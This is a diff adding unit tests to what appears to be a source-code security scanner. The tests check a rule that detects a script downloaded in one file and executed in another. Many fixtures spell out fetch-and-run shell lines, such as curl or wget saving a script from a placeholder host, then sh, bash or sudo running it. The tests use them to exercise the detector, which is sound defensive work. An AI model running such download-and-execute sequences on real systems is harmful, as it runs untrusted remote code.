@@ -845,6 +845,202 @@ class Suite(unittest.TestCase):
                          ["code.split_download_and_execute_remote_name_candidate"])
         self.assertEqual(findings[0]["matches"], 1)
 
+    def test_cross_file_download_and_execute_detected(self):
+        # G37: a download saved in one file and executed in another —
+        # the shape every shipped rule misses, because the G25/G29
+        # matchers see one scanned file at a time. The correlation
+        # reports file indices and a pair count only, never filenames
+        # or matching text. Both download forms count (explicit output
+        # and remote name), and file order in the manifest does not
+        # matter: a later file may download what an earlier file runs.
+        cases = (
+            ([b"curl -sSL -o setup.sh https://example.invalid/setup.sh\n",
+              b"sh setup.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}]),
+            ([b"wget -O install.sh https://example.invalid/install.sh\n",
+              b"bash install.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}]),
+            ([b"curl -O https://example.invalid/setup.sh\n",
+              b"sh ./setup.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}]),
+            ([b"wget https://example.invalid/run.sh\n",
+              b"chmod +x run.sh && ./run.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}]),
+            ([b"curl --output /tmp/run.sh https://example.invalid/run.sh\n",
+              b"/tmp/run.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}]),
+            ([b"curl -sSL -o setup.sh https://example.invalid/setup.sh\n",
+              b"sudo /bin/bash setup.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}]),
+            # Two names downloaded in one file and both executed in
+            # another are one correlation with two pairs.
+            ([b"curl -o a.sh https://example.invalid/a.sh\n"
+              b"curl -o b.sh https://example.invalid/b.sh\n",
+              b"sh a.sh\nsh b.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 2}]),
+            # The same name downloaded in two files and executed in a
+            # third is two correlations, one per downloading file.
+            ([b"curl -o setup.sh https://example.invalid/setup.sh\n",
+              b"sh setup.sh\n",
+              b"curl -o setup.sh https://example.invalid/setup.sh\n"],
+             [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1},
+              {"download_file_index": 2, "execution_file_index": 1, "pairs": 1}]),
+            # Manifest order does not matter: the execution may sit in
+            # an earlier file than the download.
+            ([b"sh setup.sh\n",
+              b"curl -o setup.sh https://example.invalid/setup.sh\n"],
+             [{"download_file_index": 1, "execution_file_index": 0, "pairs": 1}]),
+        )
+        for files, expected in cases:
+            result = bg.correlate_cross_file_download_execute(files)
+            self.assertEqual(result["schema"], "bastionglass.cross-file-correlation.v1")
+            self.assertFalse(result["correlations_capped"])
+            self.assertEqual(result["security_verdict"], "not_provided")
+            self.assertEqual(
+                [{key: item[key] for key in ("download_file_index", "execution_file_index", "pairs")}
+                 for item in result["correlations"]], expected)
+            for item in result["correlations"]:
+                self.assertEqual(item["classification"], "candidate_requires_review")
+
+    def test_cross_file_download_and_execute_negatives(self):
+        # A download alone, an execution alone, downloading one file
+        # while running another, a download followed by inspection or
+        # removal in the other file, a path mismatch in either
+        # direction, a remote-name URL with no usable local name, a
+        # comment mention, an execution through "sh -c", or a case
+        # mismatch: none of these is a cross-file split
+        # download-and-execute of the same file. (A prefix-related
+        # name — executing "setup.sh.old" after a download of
+        # "setup.sh" — DOES correlate, like the G25 rule; see
+        # test_cross_file_prefix_name_matches_like_g25.)
+        for files in (
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n"],
+            [b"sh setup.sh\n"],
+            [b"curl -o a.sh https://example.invalid/a.sh\n", b"sh b.sh\n"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", b"cat setup.sh\n"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", b"tar -xzf setup.sh\n"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", b"rm setup.sh\n"],
+            [b"curl -o sub/setup.sh https://example.invalid/setup.sh\n", b"sh setup.sh\n"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", b"sh sub/setup.sh\n"],
+            [b"curl -O https://example.invalid/\n", b"sh setup.sh\n"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", b"# run setup.sh later\n"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", b"sh -c setup.sh\n"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", b"sh Setup.sh\n"],
+        ):
+            result = bg.correlate_cross_file_download_execute(files)
+            self.assertEqual(result["correlations"], [], files)
+        # Download and execution in the SAME file is the G25 shape,
+        # not a cross-file correlation: the rule fires, the
+        # correlation stays empty.
+        files = [b"curl -o setup.sh https://example.invalid/setup.sh\nsh setup.sh\n"]
+        findings = bg.inspect_source(files[0])["findings"]
+        self.assertEqual([f["rule_id"] for f in findings],
+                         ["code.split_download_and_execute_candidate"])
+        self.assertEqual(
+            bg.correlate_cross_file_download_execute(files)["correlations"], [])
+
+    def test_cross_file_prefix_name_matches_like_g25(self):
+        # The correlation shares the G25/G29 execution shape, including
+        # its recorded narrowness: a downloaded name followed by a word
+        # boundary matches, so executing "setup.sh.old" in another file
+        # correlates with a download of "setup.sh" — the same
+        # false-positive class the G25 rule already has, kept as one
+        # documented narrowness rather than a second behaviour.
+        for second in (b"sh setup.sh.old\n", b"./setup.sh.old\n"):
+            result = bg.correlate_cross_file_download_execute(
+                [b"curl -o setup.sh https://example.invalid/setup.sh\n", second])
+            self.assertEqual(len(result["correlations"]), 1)
+            self.assertEqual(result["correlations"][0]["pairs"], 1)
+
+    def test_cross_file_download_and_execute_in_shell_scripts(self):
+        # Synthetic multi-file workspace: one script downloads, the
+        # other runs the downloaded file.
+        (self.project / "fetch.sh").write_text(
+            "#!/bin/sh\ncurl -sSL -o setup.sh https://example.invalid/setup.sh\n")
+        (self.project / "run.sh").write_text("#!/bin/sh\nsh setup.sh\n")
+        result = bg.correlate_cross_file_download_execute(
+            [self.read("fetch.sh"), self.read("run.sh")])
+        self.assertEqual(
+            [{key: item[key] for key in ("download_file_index", "execution_file_index", "pairs")}
+             for item in result["correlations"]],
+            [{"download_file_index": 0, "execution_file_index": 1, "pairs": 1}])
+        # A download followed only by inspection in the other file
+        # does not correlate.
+        (self.project / "inspect.sh").write_text("#!/bin/sh\nsha256sum setup.sh\n")
+        result = bg.correlate_cross_file_download_execute(
+            [self.read("fetch.sh"), self.read("inspect.sh")])
+        self.assertEqual(result["correlations"], [])
+
+    def test_cross_file_download_and_execute_malformed_not_processed(self):
+        for files in (
+            [b"\xff", b"sh setup.sh\n"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", b"a\x00b"],
+            [b"curl -o setup.sh https://example.invalid/setup.sh\n", "sh setup.sh\n"],
+            "not a list",
+            [],
+            [b"sh setup.sh\n"] * 129,
+        ):
+            with self.assertRaises(bg.BoundaryError):
+                bg.correlate_cross_file_download_execute(files)
+        with self.assertRaises(bg.BoundaryError) as caught:
+            bg.correlate_cross_file_download_execute([])
+        self.assertEqual(str(caught.exception), "invalid_correlation")
+
+    def test_cross_file_download_and_execute_size_cap(self):
+        with self.assertRaises(bg.BoundaryError) as caught:
+            bg.correlate_cross_file_download_execute([b"a" * (bg.MAX_FILE_BYTES + 1)])
+        self.assertEqual(str(caught.exception), "file_limit")
+        with self.assertRaises(bg.BoundaryError) as caught:
+            bg.correlate_cross_file_download_execute(
+                [b"a" * bg.MAX_FILE_BYTES] * 17)
+        self.assertEqual(str(caught.exception), "file_limit")
+
+    def test_cross_file_distinct_download_names_capped(self):
+        # The execution alternation is built over the union of
+        # downloaded names, so the distinct-name count is capped: a
+        # manifest naming more than MAX_CORRELATION_NAMES distinct
+        # downloaded files is rejected instead of correlating.
+        def downloads(count):
+            return b"".join(
+                b"curl -o t%d.sh https://example.invalid/x%d\n" % (i, i)
+                for i in range(count))
+        self.assertEqual(
+            len(bg.correlate_cross_file_download_execute(
+                [downloads(bg.MAX_CORRELATION_NAMES), b"sh t0.sh\n"]
+            )["correlations"]), 1)
+        with self.assertRaises(bg.BoundaryError) as caught:
+            bg.correlate_cross_file_download_execute(
+                [downloads(bg.MAX_CORRELATION_NAMES + 1), b"sh t0.sh\n"])
+        self.assertEqual(str(caught.exception), "invalid_correlation")
+
+    def test_cross_file_download_and_execute_many_downloads_stay_fast(self):
+        # Two linear passes per file (one collecting downloads, one
+        # collecting executions) plus set intersection: a download-heavy
+        # file and a 128-file manifest must still correlate quickly.
+        raw = b"curl -o setup.sh https://example.invalid/x\n" * 2000
+        start = time.monotonic()
+        result = bg.correlate_cross_file_download_execute([raw, b"sh setup.sh\n"])
+        self.assertLess(time.monotonic() - start, 2.0)
+        self.assertEqual(len(result["correlations"]), 1)
+        files = [b"curl -O https://example.invalid/tool%d.sh\n" % i for i in range(127)]
+        files.append(b"".join(b"sh tool%d.sh\n" % i for i in range(127)))
+        start = time.monotonic()
+        result = bg.correlate_cross_file_download_execute(files)
+        self.assertLess(time.monotonic() - start, 2.0)
+        self.assertEqual(len(result["correlations"]), 127)
+        self.assertFalse(result["correlations_capped"])
+
+    def test_cross_file_correlations_capped_at_1000(self):
+        # More than MAX_CORRELATIONS distinct file pairs: the list is
+        # capped and the cap is declared, never silently truncated.
+        files = [b"curl -o tool%d.sh https://example.invalid/tool%d.sh\n" % (i, i)
+                 for i in range(64)]
+        execute_all = b"".join(b"sh tool%d.sh\n" % i for i in range(64))
+        files.extend([execute_all] * 64)
+        result = bg.correlate_cross_file_download_execute(files)
+        self.assertEqual(len(result["correlations"]), bg.MAX_CORRELATIONS)
+        self.assertTrue(result["correlations_capped"])
+
     def test_missing_file_error_is_fixed_and_redacted(self):
         report = self.scan(["private-name.py"])
         self.assertFalse(report["complete"])
